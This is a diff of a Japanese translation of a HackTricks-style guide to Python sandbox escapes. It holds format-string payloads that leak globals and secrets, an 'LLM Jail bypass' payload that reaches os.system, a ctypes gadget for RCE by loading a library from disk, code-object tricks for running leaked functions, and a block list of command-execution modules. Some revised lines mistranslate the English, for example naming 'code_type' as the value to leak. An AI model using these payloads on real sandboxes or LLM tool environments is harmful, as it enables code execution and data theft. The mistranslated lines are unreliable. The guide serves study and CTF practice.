-さらに、**コマンドを実行する関数を呼び出せる他のライブラリ**があると思われる場合は、候補となるライブラリ内の**関数名でフィルタリング**することもできます。
+さらに、**ほかのライブラリ**も**コマンド実行関数を呼び出せる**と思われる場合は、候補となるライブラリ内の**関数名で絞り込む**こともできます。
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## 組み込み関数、グローバル変数などの再帰的な検索
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>組み込み関数とグローバル変数の再帰検索...
 
 > [!WARNING]
-> これは**素晴らしい**です。**globals、builtins、openなどのオブジェクトを探している**なら、このスクリプトを使って、そのオブジェクトを見つけられる場所を**再帰的に検索してください。**
+> これはまさに**素晴らしい**機能です。globals、builtins、openなどの**オブジェクトを探している**場合は、このスクリプトを使って**そのオブジェクトが見つかる場所を再帰的に検索できます。**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-You can check the output of this script on this page:
+このスクリプトの出力は、次のページで確認できます：
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Python Format String
+## <span class="translation-source-anchor" id="python-format-string"></span>Pythonの書式文字列
 
-**フォーマット**される**文字列**を Python に**送信**すると、`{}` を使って**Python の内部情報**にアクセスできます。たとえば、前述の例を使って globals や builtins にアクセスできます。<sup>[[14]](#references)</sup>
+Pythonに**文字列**を**フォーマット**させる場合、**渡す**ことで、`{}`を使って**Pythonの内部情報にアクセスできます。** たとえば、前述の例を使ってglobalsやbuiltinsにアクセスできます。<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-通常の方法で **dot** を使って **属性にアクセス**できることに注目してください。例: `people_obj.__init__`。また、引用符なしの **parenthesis** を使って **dict の要素**にもアクセスできます。例: `__globals__[CONFIG]`
+**属性には**、`people_obj.__init__`のように**ドット**で通常どおりアクセスでき、**辞書の要素には**、引用符なしの**角括弧**を使って`__globals__[CONFIG]`のようにアクセスできる点にも注目してください。
 
-さらに、`.__dict__` を使うとオブジェクトの要素を列挙できることにも注目してください。例: `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
+また、`.__dict__`を使うと、オブジェクトの要素を列挙できる点にも注目してください。`get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-format string のその他の興味深い特徴として、`!s`、`!r`、`!a` をそれぞれ追加することで、指定したオブジェクトに対して **`str`**、**`repr`**、**`ascii`** の **関数を実行**できる点があります。
+書式文字列のもう一つの興味深い特性は、指定したオブジェクトに対して**実行**できる**関数** **`str`**、**`repr`** および **`ascii`** も同様に実行でき、指定したオブジェクトにそれぞれ **`!s`**、**`!r`**、**`!a`** を追加します：
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-さらに、クラス内で**新しいformatterを実装する**ことも可能です:
+さらに、クラス内で**新しいフォーマッターを定義する**ことも可能です：
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**format** **string**の例は[**https://pyformat.info/**](https://pyformat.info)にさらに掲載されています
+**その他の例**は、**書式** **文字列**の例について、[**https://pyformat.info/**](https://pyformat.info)でさらにご覧いただけます。
 
 > [!CAUTION]
-> Pythonの内部オブジェクトから機密情報を**読み取る**gadgetsについては、以下のページも確認してください:
+> また、**Pythonの内部オブジェクトから機密情報を読み取る**ガジェットについては、次のページもご覧ください：
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### 機密情報開示Payloads
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>機密情報漏えいペイロード
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### LLM Jails bypass
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>LLM Jailのバイパス
 
-[こちら](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)より: `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
+[こちら](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)から：`().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### format からライブラリをロードして RCE
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>書式文字列からライブラリを読み込んでRCEを実現
 
-[このwriteupの**TypeMonkey chall**](https://corgi.rip/posts/buckeye-writeups/)によると、pythonのformat string vulnerabilityを悪用して、ディスクから任意のライブラリをロードできます。<sup>[[13]](#references)</sup>
+[**このwriteupのTypeMonkeyチャレンジ**](https://corgi.rip/posts/buckeye-writeups/)によると、Pythonの書式文字列の脆弱性を悪用すれば、ディスク上の任意のライブラリを読み込めます。<sup>[[13]](#references)</sup>
 
-念のため説明すると、pythonでは何らかの操作を行うたびに、何らかの関数が実行されます。たとえば、`2*3`では**`(2).mul(3)`**が実行され、`{'a':'b'}['a']`では**`{'a':'b'}.__getitem__('a')`**が実行されます。
+念のために説明すると、Pythonで何らかの操作を実行するたびに、何らかの関数が呼び出されます。たとえば、`2*3`は **`(2).mul(3)`** を実行し、**`{'a':'b'}['a']`** は **`{'a':'b'}.__getitem__('a')`** として実行されます。
 
-このような例は、[**Python execution without calls**](#python-execution-without-calls)のセクションにほかにもあります。
+このような例は、[**関数呼び出しを伴わないPythonの実行**](#python-execution-without-calls)のセクションでさらに紹介しています。
 
-pythonのformat string vulnでは関数を実行できません（括弧を使えないため）。そのため、`'{0.system("/bin/sh")}'.format(os)`のようにRCEを実現することはできません。\
-しかし、`[]`は使用できます。したがって、一般的なpythonライブラリに任意のコードを実行する**`__getitem__`**または**`__getattr__`**メソッドがあれば、それらを悪用してRCEを実現できます。
+Pythonの書式文字列の脆弱性では関数を実行できません（括弧を使えないため）。そのため、`'{0.system("/bin/sh")}'.format(os)`のようにしてRCEを実現することはできません。\
+ただし、`[]`は使用できます。そのため、一般的なPythonライブラリに任意のコードを実行する **`__getitem__`** または **`__getattr__`** メソッドがあれば、それを悪用してRCEを実現できます。
 
-writeupでは、このようなpythonのガジェットを探すために[**Github検索クエリ**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code)を紹介しています。そこで見つかったのが、こちらの[例](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463)です:
+Pythonでこのようなガジェットを探すため、writeupでは[**GitHubの検索クエリ**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code)を提案しています。そこで見つかったのが[こちら](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463)です：
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-この gadget を使うと、**ディスクからライブラリをロード**できます。そのため、攻撃対象サーバーに、正しくコンパイルしたロード対象のライブラリを何らかの方法で**書き込むかアップロードする**必要があります。
+このガジェットを使うと、**ディスクからライブラリを読み込む**ことができます。そのため、ライブラリを正しくコンパイルして攻撃対象のサーバーに読み込ませるには、何らかの方法で**ライブラリを書き込むかアップロードする**必要があります。
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-この challenge は実際には、サーバー上のディスクに任意のファイルを作成できる、別の脆弱性を悪用しています。
+このチャレンジでは実際には、サーバー上の任意のファイルを作成できる、別の脆弱性を悪用します。
 
-## Python オブジェクトの解析
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Pythonオブジェクトの解析
 
 > [!TIP]
-> **python bytecode** について詳しく**学びたい**場合は、このテーマに関する**素晴らしい**記事を読んでください: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> このトピックについて**詳しく学びたい**場合は、**Pythonバイトコード**を深く解説した、**素晴らしい**記事をお読みください: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-一部の CTF では、flag が存在する**カスタム関数**の名前が与えられ、その**関数**の**内部**を調べて flag を取り出す必要があります。
+CTFによっては、フラグが格納されている**独自関数の名前**が提示され、そのフラグを取り出すために**関数**の**内部**を調べる必要があります。
 
-調査する関数は次のとおりです。
+調査する関数は次のとおりです:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>ディレクトリ
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>グローバル変数
 
-`__globals__` と `func_globals`（同じ）は、グローバル環境を取得します。例では、インポートされたモジュールや、宣言されたグローバル変数とその内容を確認できます:
+`__globals__`と`func_globals`（同じ）はグローバル環境を取得します。この例では、インポートされたモジュールやグローバル変数と、宣言されたその内容を確認できます:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**globalsを取得できる場所についてはこちら**](#globals-and-locals)
+[**グローバル変数を取得できる場所についてはこちら**](#globals-and-locals)
 
-### **関数コードへのアクセス**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**関数のコードへのアクセス**
 
-**`__code__`** と `func_code`: 関数の**コードオブジェクトを取得する**ために、この関数の**属性**に**アクセス**できます。
+**`__code__`** と`func_code`: 関数のこの**属性**に**アクセス**すると、関数の**コードオブジェクトを取得**できます。
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### コード情報の取得
+### <span class="translation-source-anchor" id="getting-code-information"></span>コード情報の取得
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **関数の逆アセンブル**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**関数の逆アセンブル**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Python sandboxで`dis`をimportできない場合でも、関数の**bytecode**（`get_flag.func_code.co_code`）を取得して、ローカルで**disassemble**できることに注意してください。読み込まれる変数の内容（`LOAD_CONST`）は確認できませんが、`LOAD_CONST`は読み込まれる変数のoffsetも示すため、`get_flag.func_code.co_consts`から推測できます。
+**Pythonサンドボックスで`dis`をインポートできない場合**は、関数の**バイトコード**（`get_flag.func_code.co_code`）を取得して、ローカル環境で**逆アセンブル**できます。読み込まれる変数の内容（`LOAD_CONST`）は表示されませんが、`get_flag.func_code.co_consts`から推測できます。`LOAD_CONST`には読み込まれる変数のオフセットも示されているためです。
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Python のコンパイル
+## <span class="translation-source-anchor" id="compiling-python"></span>Pythonのコンパイル
 
-何らかの方法で、**実行できない関数の情報を dump できる**ものの、その関数を**実行する必要がある**状況を想像してみましょう。\
-次の例のように、その関数の **code object にアクセスできても**、disassemble を読むだけでは flag の計算方法が**わかりません**（`calc_flag` 関数がもっと複雑な場合を想像してください）。<sup>[[3]](#references)</sup>
+ここで、実行できない関数について**何らかの方法で情報をダンプできる**ものの、それを**実行する** **必要がある**状況を想像してみましょう。\
+次の例のように、その関数の**コードオブジェクトにアクセスできます**が、逆アセンブル結果を読むだけでは、**フラグの計算方法がわかりません**（_より複雑な`calc_flag`関数を想像してください_）。<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### code objectの作成
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>コードオブジェクトの作成
 
-まず、leakされた関数を実行するためのcode objectを作成できるように、**code objectの作成と実行方法**を知る必要があります。
+まず、**コードオブジェクトを作成して実行する方法**を知る必要があります。そうすれば、漏えいした関数を実行するコードオブジェクトを作成できます:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> Python のバージョンによって、`code_type` の**パラメータ**の順序が異なる場合があります。使用している Python のバージョンでパラメータの順序を確認する最善の方法は、次を実行することです:
+> Pythonのバージョンによって、`code_type`の**パラメーター**は**順序が異なる**場合があります。使用中のPythonバージョンでパラメーターの順序を確認するには、次のコマンドを実行するのが最善です:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### leakされた関数の再作成
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>漏えいした関数の再作成
 
 > [!WARNING]
-> 以下の例では、関数を再作成するために必要なすべてのデータを、関数のコードオブジェクトから直接取得します。**実際の例**では、関数を実行するためのすべての**値**を、**あなたが leak する必要があります**。
+> 次の例では、関数のコードオブジェクトから、関数を再作成するために必要なデータをすべて直接取得します。**実際の例**では、関数を実行するために必要な**値**は、**漏えいさせる必要がある** **`code_type`** です。
 
 ```python
 fc = get_flag.__code__
@@ -1171,12 +1171,12 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### 防御のバイパス
+### <span class="translation-source-anchor" id="bypass-defenses"></span>防御の回避
 
-この投稿の冒頭にある前の例では、**`compile`関数を使って任意のPythonコードを実行する方法**がわかります。これは、ループなどを含む**スクリプト全体を1行で実行できる**ため興味深いです（**`exec`**を使っても同じことができます）。\
-いずれにしても、ローカルマシンで**コンパイル済みオブジェクトを作成**し、それを**CTFマシンで**実行すると便利な場合があります（たとえば、CTF環境に`compile`関数がない場合です）。
+この記事の冒頭にある前の例では、**`compile`関数を使って任意のPythonコードを実行する方法**が分かります。これは、ループなども含む**スクリプト全体を** **1行で**実行できるため興味深いです（**`exec`** を使っても同じことができます）。\
+いずれにせよ、ローカルマシン上で**作成**した**コンパイル済みオブジェクト**を**CTFマシン**で実行すると便利な場合があります（たとえば、CTF環境に`compiled`関数がない場合など）。
 
-たとえば、_./poc.py_を読み込む関数を手動でコンパイルして実行してみましょう。
+たとえば、_./poc.py_ を読み込む関数を手動でコンパイルして実行してみましょう。
 
 ```python
 #Locally
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-`eval`や`exec`にアクセスできない場合は、**適切な関数**を作成できますが、直接呼び出すと通常、_restricted modeではconstructorにアクセスできません_というエラーになります。そのため、この関数を呼び出すには、**restricted environmentにない関数**が必要です。
+`eval`または`exec`にアクセスできない場合は、**適切な関数**を作成できますが、直接呼び出すと通常、次のエラーが発生します: _制限モードではコンストラクターにアクセスできません_。そのため、この関数を呼び出すには、**制限された環境の外部にある関数が必要です。**
 
 ```python
 #Compile a regular print
@@ -1215,23 +1215,23 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## コンパイル済みPythonの逆コンパイル
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>コンパイル済みPythonコードの逆コンパイル
 
-[**https://www.decompiler.com/**](https://www.decompiler.com)のようなツールを使うと、コンパイル済みのPythonコードを**逆コンパイル**できます。
+[**https://www.decompiler.com/**](https://www.decompiler.com)などのツールを使えば、コンパイル済みのPythonコードを**逆コンパイル**できます。
 
-**このチュートリアルを確認してください**:
+**こちらのチュートリアルをご覧ください**]：
 
 
 {{#ref}}
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Pythonのその他の情報
+## <span class="translation-source-anchor" id="misc-python"></span>Pythonいろいろ
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>アサート
 
-`-O`パラメータを指定して最適化モードでPythonを実行すると、assert文と、**debug**の値に依存するコードが削除されます。\
-そのため、次のようなチェックは機能しません:<sup>[[6]](#references)</sup>
+`-O`パラメーターを指定して最適化付きで実行すると、Pythonはアサート文と**debug**の値に依存するコードを削除します。\
+したがって、次のようなチェックは<sup>[[6]](#references)</sup>
 
 ```python
 def check_permission(super_user):
@@ -1242,28 +1242,28 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-バイパスされます
+回避されます
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Python Sandboxからの脱出 - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Python sandboxからの脱出 (NdH 2013 quals writeup)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Python 'sandbox'からの脱出](https://gynvael.coldwind.pl/n/python_sandbox_escape)
-- [5] [Evalは本当に危険](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Assertionによってハッキングされる仕組み](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
-- [7] [CVE-2023-33733 (ReportLab rl_safe_evalの式評価によるRCE) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoCとwrite-up](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – xhtml2pdf/ReportLab CVE-2023-33733を悪用してRCEを獲得](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – Mirth Connect XStream RCE、Mirthのhash cracking、Flask f-string evalによるprivilege escalation](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: Author writeups (英語)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [LLM RCEの解剖 - CyberArk Threat Research Blog](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [BuckeyeCTF 2024 Author Writeups](https://corgi.rip/posts/buckeye-writeups/)
+- [2] [Pythonサンドボックスの脱出 - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Pythonサンドボックスからの脱出（NdH 2013予選の write-up）](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Python「サンドボックス」からの脱出](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [5] [evalは本当に危険](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
+- [6] [アサーションがハッキングにつながる仕組み](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [7] [CVE-2023-33733（ReportLab rl_safe_eval式評価によるRCE）– NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
+- [8] [c53elyas/CVE-2023-33733 PoCと解説](https://github.com/c53elyas/CVE-2023-33733)
+- [9] [0xdf: University (HTB) – xhtml2pdf/ReportLab CVE-2023-33733を悪用したRCEの獲得](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
+- [10] [0xdf: HTB Interpreter – Mirth ConnectのXStream RCE、Mirthのハッシュ解読、Flaskのf-string evalによる権限昇格](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
+- [11] [SECCON CTF 2022 予選：作成者による解説（英語）](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
+- [12] [LLMのRCEの解剖 - CyberArk Threat Research Blog](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
+- [13] [BuckeyeCTF 2024 作成者による解説](https://corgi.rip/posts/buckeye-writeups/)
 - [14] [GeeksforGeeks – Pythonのstr.format()における脆弱性](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [15] [ur4ndom – GCTF 2022 ツリーボックス](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
 - [16] [checkoway.net - 雑記 - Pickle](https://checkoway.net/musings/pickle)
-- [17] [AWS MCP Python Sandboxの突破](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
-- [18] [PEP 634 - 構造的パターンマッチング: 仕様](https://peps.python.org/pep-0634/#class-patterns)
-- [19] [Pythonドキュメント - 組み込み関数: `eval()`と`str()`](https://docs.python.org/3/library/functions.html)
+- [17] [AWS MCP Pythonサンドボックスを突破する](https://xplo1t-sec.github.io/posts/breaking-the-aws-mcp-python-sandbox/)
+- [18] [PEP 634 - 構造的パターンマッチング：仕様](https://peps.python.org/pep-0634/#class-patterns)
+- [19] [Pythonドキュメント - 組み込み関数：`eval()` と `str()`](https://docs.python.org/3/library/functions.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
